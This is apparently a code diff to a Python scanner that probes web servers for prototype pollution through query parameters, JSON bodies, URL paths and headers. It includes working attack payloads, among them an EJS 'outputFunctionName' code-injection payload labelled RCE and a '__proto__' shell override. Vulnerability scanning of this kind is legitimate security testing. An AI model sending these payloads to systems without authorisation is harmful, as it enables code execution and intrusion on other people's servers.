@@ -91,6 +91,16 @@ _DEEP_PAYLOADS = [
         "__proto__ shell injection",
         lambda c: {"__proto__": {"shell": "/proc/self/exe", "polluted": c}},
     ),
+    # __defineGetter__ (bypasses some proto-pollution guards)
+    (
+        "__defineGetter__ override",
+        lambda c: {"__defineGetter__": {"polluted": c}},
+    ),
+    # Object.assign spread pollution via __proto__
+    (
+        "__proto__ outputFunctionName (RCE in EJS)",
+        lambda c: {"__proto__": {"outputFunctionName": f"x;console.log('{c}')//"}},
+    ),
 ]
 
 
@@ -106,38 +116,43 @@ class PrototypePollutionScanner:
     async def scan(
         self, url: str, session: aiohttp.ClientSession
     ) -> List[PrototypePollutionResult]:
-        """Run all prototype pollution tests against a URL.
-
-        Args:
-            url: Target URL
-            session: aiohttp session with appropriate headers/proxy
-
-        Returns:
-            List of PrototypePollutionResult for confirmed/suspected vulns
-        """
+        """Run all prototype pollution tests against a URL."""
         results: List[PrototypePollutionResult] = []
 
         # Detect if backend is Node.js/Express (higher confidence if so)
         is_node = await self._detect_node(url, session)
 
+        # Cache baseline once (avoid redundant HTTP requests)
+        baseline = await self._get_baseline(url, session)
+        if baseline is None:
+            return results
+
         # Phase 1: Query parameter injection
-        qp_results = await self._test_query_params(url, session, is_node)
+        qp_results = await self._test_query_params(url, session, is_node, baseline)
         results.extend(qp_results)
 
         # Phase 2: JSON body injection
-        json_results = await self._test_json_body(url, session, is_node)
+        json_results = await self._test_json_body(url, session, is_node, baseline)
         results.extend(json_results)
 
         # Phase 3: Deep nested payloads (JSON only)
-        deep_results = await self._test_deep_payloads(url, session, is_node)
+        deep_results = await self._test_deep_payloads(url, session, is_node, baseline)
         results.extend(deep_results)
+
+        # Phase 4: URL path segment pollution
+        path_results = await self._test_path_segment(url, session, is_node, baseline)
+        results.extend(path_results)
+
+        # Phase 5: Header-based pollution
+        header_results = await self._test_header_pollution(url, session, is_node, baseline)
+        results.extend(header_results)
 
         return results
 
     async def _detect_node(
         self, url: str, session: aiohttp.ClientSession
     ) -> bool:
-        """Check if the target runs Node.js/Express via response headers."""
+        """Check if the target runs Node.js/Express/Deno/Bun via response headers."""
         try:
             async with self._semaphore:
                 async with session.get(
@@ -147,29 +162,28 @@ class PrototypePollutionScanner:
                     powered = resp.headers.get("X-Powered-By", "").lower()
                     server = resp.headers.get("Server", "").lower()
                     # Express sets X-Powered-By: Express by default
-                    if "express" in powered or "next.js" in powered:
+                    if any(fw in powered for fw in ("express", "next.js", "koa", "hapi", "fastify")):
                         return True
-                    if "node" in server or "deno" in server:
+                    if any(rt in server for rt in ("node", "deno", "bun")):
                         return True
-                    # Check for common Node.js response patterns
+                    # JSON API with no explicit server header — likely Node.js
                     ct = resp.headers.get("Content-Type", "")
-                    if "application/json" in ct:
-                        # JSON APIs are more likely Node.js
-                        return False  # Can't confirm, but still test
+                    if "application/json" in ct and not server:
+                        return True
+                    # ETag format: W/"xx-hash" is typical of Express
+                    etag = resp.headers.get("ETag", "")
+                    if re.match(r'W/"[0-9a-f]+-[0-9a-zA-Z+/=]+"', etag):
+                        return True
         except Exception:
             pass
         return False
 
     async def _test_query_params(
-        self, url: str, session: aiohttp.ClientSession, is_node: bool
+        self, url: str, session: aiohttp.ClientSession, is_node: bool,
+        baseline: Dict,
     ) -> List[PrototypePollutionResult]:
         """Test prototype pollution via query parameters."""
         results = []
-
-        # Get baseline response
-        baseline = await self._get_baseline(url, session)
-        if baseline is None:
-            return results
 
         for technique, _, qp_gen in _PROTO_PAYLOADS:
             try:
@@ -209,13 +223,11 @@ class PrototypePollutionScanner:
         return results
 
     async def _test_json_body(
-        self, url: str, session: aiohttp.ClientSession, is_node: bool
+        self, url: str, session: aiohttp.ClientSession, is_node: bool,
+        baseline: Dict,
     ) -> List[PrototypePollutionResult]:
         """Test prototype pollution via JSON body POST/PUT."""
         results = []
-        baseline = await self._get_baseline(url, session)
-        if baseline is None:
-            return results
 
         for technique, json_gen, _ in _PROTO_PAYLOADS:
             for method in ("POST", "PUT", "PATCH"):
@@ -255,13 +267,11 @@ class PrototypePollutionScanner:
         return results
 
     async def _test_deep_payloads(
-        self, url: str, session: aiohttp.ClientSession, is_node: bool
+        self, url: str, session: aiohttp.ClientSession, is_node: bool,
+        baseline: Dict,
     ) -> List[PrototypePollutionResult]:
         """Test deep/advanced prototype pollution payloads."""
         results = []
-        baseline = await self._get_baseline(url, session)
-        if baseline is None:
-            return results
 
         for technique, json_gen in _DEEP_PAYLOADS:
             try:
@@ -346,10 +356,11 @@ class PrototypePollutionScanner:
             signals.append("new_polluted_key")
 
         # 3. Status code changed dramatically (500 = crash from pollution)
+        #    Exclude 404/405/301/302/303 as they indicate routing, not pollution
         if status == 500 and baseline["status"] != 500:
             confidence += 0.25
             signals.append("server_error")
-        elif status != baseline["status"]:
+        elif status != baseline["status"] and status not in (301, 302, 303, 404, 405):
             confidence += 0.15
             signals.append("status_changed")
 
@@ -394,3 +405,95 @@ class PrototypePollutionScanner:
             )
 
         return is_vuln, confidence
+
+    # ──────────────────────────────────────────────────────────
+    # Phase 4: URL path segment pollution
+    # ──────────────────────────────────────────────────────────
+
+    async def _test_path_segment(
+        self, url: str, session: aiohttp.ClientSession, is_node: bool,
+        baseline: Dict,
+    ) -> List[PrototypePollutionResult]:
+        """Test prototype pollution via URL path segments.
+        
+        Some Express routers pass path segments through param parsers
+        that can trigger prototype pollution (e.g. /api/__proto__/polluted).
+        """
+        results = []
+        parsed = urllib.parse.urlparse(url)
+        base = f"{parsed.scheme}://{parsed.netloc}"
+
+        path_payloads = [
+            ("__proto__/polluted", f"{base}/__proto__/polluted/{_CANARY}"),
+            ("constructor/prototype", f"{base}/constructor/prototype/polluted/{_CANARY}"),
+            ("__proto__ in REST param", f"{base}/api/__proto__?polluted={_CANARY}"),
+        ]
+
+        for technique, test_url in path_payloads:
+            try:
+                canary = f"{_CANARY}_path"
+                async with self._semaphore:
+                    async with session.get(
+                        test_url,
+                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                        allow_redirects=True, ssl=False,
+                    ) as resp:
+                        status = resp.status
+                        body = await resp.text()
+
+                vuln, conf = self._analyze_response(baseline, status, body, canary, is_node)
+                if vuln:
+                    results.append(PrototypePollutionResult(
+                        url=url, technique=f"path segment: {technique}",
+                        vector=f"GET {test_url}", confidence=conf,
+                        vulnerable=True, details=f"Status: {status}",
+                    ))
+            except Exception as e:
+                logger.debug(f"Proto path test failed: {e}")
+        return results
+
+    # ──────────────────────────────────────────────────────────
+    # Phase 5: Header-based pollution
+    # ──────────────────────────────────────────────────────────
+
+    async def _test_header_pollution(
+        self, url: str, session: aiohttp.ClientSession, is_node: bool,
+        baseline: Dict,
+    ) -> List[PrototypePollutionResult]:
+        """Test prototype pollution via HTTP headers.
+        
+        Some middleware parses headers into objects that may be
+        vulnerable to prototype pollution via crafted header names.
+        """
+        results = []
+        canary = f"{_CANARY}_hdr"
+
+        header_payloads = [
+            ("__proto__[polluted]", canary),
+            ("constructor[prototype][polluted]", canary),
+            ("X-Forwarded-__proto__", json.dumps({"polluted": canary})),
+        ]
+
+        for hdr_name, hdr_val in header_payloads:
+            try:
+                headers = {hdr_name: hdr_val}
+                async with self._semaphore:
+                    async with session.get(
+                        url, headers=headers,
+                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                        allow_redirects=True, ssl=False,
+                    ) as resp:
+                        status = resp.status
+                        body = await resp.text()
+
+                vuln, conf = self._analyze_response(baseline, status, body, canary, is_node)
+                if vuln:
+                    results.append(PrototypePollutionResult(
+                        url=url, technique=f"header pollution: {hdr_name}",
+                        vector=f"Header {hdr_name}: {hdr_val}",
+                        confidence=conf, vulnerable=True,
+                        details=f"Status: {status}",
+                    ))
+            except Exception as e:
+                logger.debug(f"Proto header test failed: {e}")
+        return results
